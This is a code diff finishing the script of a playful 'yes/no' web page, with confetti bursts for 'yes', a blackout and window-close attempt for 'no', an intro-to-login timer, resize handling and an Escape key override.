+    const colors = ['#ffd700', '#fff3a8', '#ff2d95', '#00e5ff', '#ffffff'];
+    const total = isMobile() ? 60 : 110;
+
+    for(let i = 0; i < total; i++){
+      const angle = (Math.PI * 2) * (i / total) + Math.random() * 0.4;
+      const speed = Math.random() * 7 + 2.5;
+
+      fxPieces.push({
+        x: centerX,
+        y: centerY,
+        w: Math.random() * 7 + 3,
+        h: Math.random() * 7 + 3,
+        vx: Math.cos(angle) * speed,
+        vy: Math.sin(angle) * speed - 2,
+        rot: Math.random() * Math.PI * 2,
+        vr: (Math.random() - 0.5) * 0.4,
+        color: colors[Math.floor(Math.random() * colors.length)],
+        alpha: 1,
+        gravity: 0.16,
+        burst: true
+      });
+    }
+
+    if(!fxRAF) animateFX();
+  }
+
+  /* ═══════════════════════════════════════════════════════════
+     YES / NO
+     ═══════════════════════════════════════════════════════════ */
+  yesBtn.addEventListener('click', () => {
+    goTo('happy');
+
+    setTimeout(() => {
+      revealLines(happyCard, 430, 400, () => {
+        happyFooter.classList.add('show');
+        launchConfetti();
+
+        // second wave
+        setTimeout(launchConfetti, 1800);
+      });
+    }, 500);
+  });
+
+  noBtn.addEventListener('click', () => {
+    goTo('sad');
+
+    setTimeout(() => {
+      blackout.classList.add('active');
+
+      // attempt to close the window
+      setTimeout(() => {
+        try{
+          window.close();
+        }catch(err){ /* browsers block this */ }
+
+        // fallback: keep the blackout forever
+      }, 3000);
+    }, 3400);
+  });
+
+  /* ═══════════════════════════════════════════════════════════
+     INTRO → LOGIN
+     ═══════════════════════════════════════════════════════════ */
+  function startIntroTimer(){
+    setTimeout(() => {
+      goTo('login');
+
+      setTimeout(() => {
+        if(loginInput) loginInput.focus();
+      }, 900);
+    }, CONFIG.INTRO_DURATION);
+  }
+
+  /* ═══════════════════════════════════════════════════════════
+     RESIZE HANDLING
+     ═══════════════════════════════════════════════════════════ */
+  let resizeTimer = null;
+
+  window.addEventListener('resize', () => {
+    clearTimeout(resizeTimer);
+    resizeTimer = setTimeout(() => {
+      resizeBG();
+      buildParticles();
+      resizeFX();
+    }, 180);
+  });
+
+  /* ═══════════════════════════════════════════════════════════
+     KEYBOARD SHORTCUTS (secret)
+     ═══════════════════════════════════════════════════════════ */
+  window.addEventListener('keydown', (e) => {
+    // Escape → nothing (prevent accidental exit)
+    if(e.key === 'Escape'){
+      e.preventDefault();
+    }
+  });
+
+  /* ═══════════════════════════════════════════════════════════
+     BOOT
+     ═══════════════════════════════════════════════════════════ */
+  function boot(){
+    initBG();
+    resizeFX();
+    startIntroTimer();
+  }
+
+  if(document.readyState === 'loading'){
+    document.addEventListener('DOMContentLoaded', boot);
+  } else {
+    boot();
+  }
+
+})();
 </script>
-
 </body>
-</html>
+    </html>
